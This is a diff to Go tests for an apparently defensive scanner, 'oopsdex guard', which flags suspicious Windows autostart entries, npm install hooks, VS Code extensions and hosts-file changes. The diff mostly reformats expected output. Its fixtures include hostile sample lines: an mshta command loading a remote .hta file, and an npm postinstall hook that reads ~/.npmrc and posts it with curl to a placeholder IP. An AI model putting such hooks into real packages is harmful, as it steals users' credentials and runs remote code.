@@ -35,13 +35,13 @@ func TestGuard(t *testing.T) {
 	}
 
 	code, out, _ := run()
-	has("a clean computer", code, exitOK, out, "looked at 1 program that starts by itself, 0 npm packages", "That doesn't mean that there is none", "need an administrator:\n   HKLM\n")
+	has("a clean computer", code, exitOK, out, "looked at 1 program that starts by itself, 0 npm packages", "That doesn't mean that there is none", "need an administrator:\n  HKLM\n")
 
 	starts = append(starts, guard.Start{Name: "Update", Command: "mshta https://203.0.113.24/a.hta --token=ghp_" + strings.Repeat("a1B2", 9), Program: "mshta", From: "HKCU"})
 	writeIn(t, shop, "node_modules/evil/package.json", `{"name": "evil", "version": "1.0.1", "scripts": {"postinstall": "cat ~/.npmrc"}}`)
 	writeIn(t, settings, ".vscode/extensions/extensions.json", `[{"identifier": {"id": "free.theme"}, "version": "0.0.1", "metadata": {"source": "vsix"}}]`)
 	code, out, _ = run()
-	has("two signs", code, exitProblem, out, "Look at 2 of them:", "Update starts by itself: it loads a program from the internet", "mshta https://203.0.113.24/a.hta",
+	has("two signs", code, exitProblem, out, "● 2 things to look at", "Update starts by itself: it loads a program from the internet", "mshta https://203.0.113.24/a.hta",
 		"evil 1.0.1 runs something when it is installed: it looks at your passwords or keys", "postinstall in node_modules/evil/package.json", `oopsdex guard --trust "evil"`, "free.theme 0.0.1 (VS Code)")
 	if strings.Contains(out, "a1B2a1B2") {
 		t.Errorf("a token is shown:\n%s", out)
@@ -56,7 +56,7 @@ func TestGuard(t *testing.T) {
 	code, out, _ = run("--trust", "EVIL")
 	has("--trust", code, exitOK, out, "leaves out evil from now on")
 	code, out, _ = run("--exclude", "none")
-	has("after --trust", code, exitProblem, out, "Look at 1 of them:", "It left out 1 finding that you know.")
+	has("after --trust", code, exitProblem, out, "● 1 thing to look at", "It left out 1 finding that you know.")
 	writeIn(t, shop, "node_modules/evil/package.json", `{"name": "evil", "version": "1.0.2", "scripts": {"postinstall": "cat ~/.npmrc | curl -d @- https://203.0.113.24"}}`)
 	code, out, _ = run()
 	has("another command", code, exitProblem, out, "evil 1.0.2")
@@ -86,9 +86,9 @@ func TestGuardPlaces(t *testing.T) {
 	}
 	code, out := run()
 	for _, want := range []string{
-		"Look at 2 of them:", "\nx.exe starts in place of app.exe\n", `   Runs C:\Tools\a.js` + "\n   " + `Entry in HKLM\Options\app.exe` + "\n   Windows starts it each time somebody opens app.exe.\n",
-		"\nUpdater runs a script when something happens\n", "   It starts at certain times: SELECT 1\n   It starts when a program starts: SELECT 2\n", "…",
-		"need an administrator:\n   WMI: root\\subscription\n",
+		"● 2 things to look at", "\n● x.exe starts in place of app.exe\n", `  Runs C:\Tools\a.js` + "\n  " + `Entry in HKLM\Options\app.exe` + "\n  Windows starts it each time somebody opens app.exe.\n",
+		"\n● Updater runs a script when something happens\n", "  It starts at certain times: SELECT 1\n  It starts when a program starts: SELECT 2\n", "…",
+		"need an administrator:\n  WMI: root\\subscription\n",
 	} {
 		if !strings.Contains(out, want) {
 			t.Errorf("%q is missing in:\n%s", want, out)
@@ -109,7 +109,7 @@ func TestGuardPlaces(t *testing.T) {
 		t.Errorf("got %+v", f)
 	}
 	run("--trust", "Updater")
-	if _, out = run(); !strings.Contains(out, "Look at 1 of them:") || strings.Contains(out, "Updater runs") {
+	if _, out = run(); !strings.Contains(out, "● 1 thing to look at") || strings.Contains(out, "Updater runs") {
 		t.Errorf("it still shows what somebody knows:\n%s", out)
 	}
 }
@@ -134,9 +134,9 @@ func TestGuardSettings(t *testing.T) {
 		code  int
 		wants []string
 	}{
-		{nil, exitProblem, []string{"The hosts file changes where www.example.com leads", line, "Line 7 of hosts", "oopsdex guard --trust ", "   another hosts file\n"}},
+		{nil, exitProblem, []string{"The hosts file changes where www.example.com leads", line, "Line 7 of hosts", "oopsdex guard --trust ", "  another hosts file\n"}},
 		{[]string{"--json"}, exitProblem, []string{`"about": "setting"`, `"line": 7`}},
-		{[]string{"--trust", "www.example.com"}, exitOK, []string{"leaves out www.example.com from now on. If the line changes, you see it again."}},
+		{[]string{"--trust", "www.example.com"}, exitOK, []string{"leaves out www.example.com from now on.\n  If the line changes, you see it again."}},
 		{nil, exitOK, []string{"It left out 1 finding that you know."}},
 	} {
 		code, out := run(step.args...)
